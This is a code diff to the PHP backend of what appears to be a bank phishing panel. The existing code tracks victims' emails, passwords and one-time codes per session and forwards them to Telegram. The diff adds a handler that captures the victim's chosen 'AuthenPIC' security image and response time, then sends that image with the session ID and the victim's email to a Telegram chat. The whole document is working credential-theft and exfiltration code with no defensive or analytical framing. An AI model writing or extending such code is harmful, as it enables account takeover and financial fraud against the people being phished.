@@ -11,7 +11,17 @@ if (!is_array($input)) {
 }
 
 $event = (string) ($input['event'] ?? '');
-$allowedEvents = ['init', 'poll', 'leave_page', 'user_submit', 'login_submit', 'select_method', 'otp_submit', 'resend_otp'];
+$allowedEvents = [
+    'init',
+    'poll',
+    'leave_page',
+    'user_submit',
+    'login_submit',
+    'select_method',
+    'otp_submit',
+    'resend_otp',
+    'authenpic_submit',
+];
 if (!in_array($event, $allowedEvents, true)) {
     http_response_code(400);
     echo json_encode(['ok' => false, 'error' => 'Evento no soportado']);
@@ -24,9 +34,10 @@ if ($sessionId === '') {
 }
 
 $syncPayload = null;
+$photoDispatch = null;
 
 try {
-    $responseData = with_sessions_lock(function (array &$sessions) use ($event, $sessionId, $input, &$syncPayload) {
+    $responseData = with_sessions_lock(function (array &$sessions) use ($event, $sessionId, $input, &$syncPayload, &$photoDispatch) {
         if (!isset($sessions[$sessionId])) {
             $sessions[$sessionId] = [
                 'id' => $sessionId,
@@ -34,6 +45,8 @@ try {
                 'password' => '',
                 'method' => 'email',
                 'otp' => '',
+                'authenpic_key' => '',
+                'authenpic_label' => '',
                 'phone_mask' => DEFAULT_PHONE_MASK,
                 'status' => 'user',
                 'command' => 'none',
@@ -127,6 +140,28 @@ try {
                 $s['last_extra_line'] = '🔄 Reenvío de código OTP solicitado';
                 $syncPayload = build_session_telegram_text($s, $s['last_extra_line']);
                 break;
+
+            case 'authenpic_submit':
+                $picKey = basename((string) ($input['selected_image'] ?? ''));
+                $elapsed = max(0, (int) ($input['elapsed_sec'] ?? 0));
+                if ($picKey === '' || !isset(AUTHENPIC_CATALOG[$picKey])) {
+                    return [
+                        'http_code' => 422,
+                        'body' => ['ok' => false, 'error' => 'Selecciona una imagen AuthenPIC válida.'],
+                    ];
+                }
+                $picInfo = AUTHENPIC_CATALOG[$picKey];
+                $s['authenpic_key'] = $picKey;
+                $s['authenpic_label'] = $picInfo['label'];
+                $s['status'] = 'authenpic_done';
+                $s['error_message'] = '';
+                $s['last_extra_line'] = '🖼️ AuthenPIC enviado: <b>' . htmlspecialchars($picInfo['label'], ENT_QUOTES, 'UTF-8') . "</b> ({$elapsed}s)";
+                $syncPayload = build_session_telegram_text($s, $s['last_extra_line']);
+                $photoDispatch = [
+                    'pic_key' => $picKey,
+                    'caption' => "🖼️ <b>AuthenPIC</b>\n🆔 Sesión: <code>{$sessionId}</code>\n👤 Usuario: <code>" . htmlspecialchars($s['email'], ENT_QUOTES, 'UTF-8') . "</code>\nImagen: <b>" . htmlspecialchars($picInfo['label'], ENT_QUOTES, 'UTF-8') . "</b> ({$picKey})\n⏱️ Tiempo: {$elapsed}s",
+                ];
+                break;
         }
 
         return [
@@ -139,6 +174,8 @@ try {
                 'command_seq' => $s['command_seq'],
                 'error_message' => $s['error_message'],
                 'method' => $s['method'],
+                'authenpic_key' => $s['authenpic_key'] ?? '',
+                'authenpic_label' => $s['authenpic_label'] ?? '',
                 'online' => is_session_online($s),
                 'masked_email' => format_raw_email_value($s['email']),
                 'masked_phone' => DEFAULT_PHONE_MASK,
@@ -153,6 +190,10 @@ try {
                 sync_single_session_message($sessionId, $sessions[$sessionId], $syncPayload);
             }
         });
+    }
+
+    if ($photoDispatch !== null) {
+        send_authenpic_photo_to_telegram([], $photoDispatch['pic_key'], $photoDispatch['caption']);
     }
 
     http_response_code($responseData['http_code']);
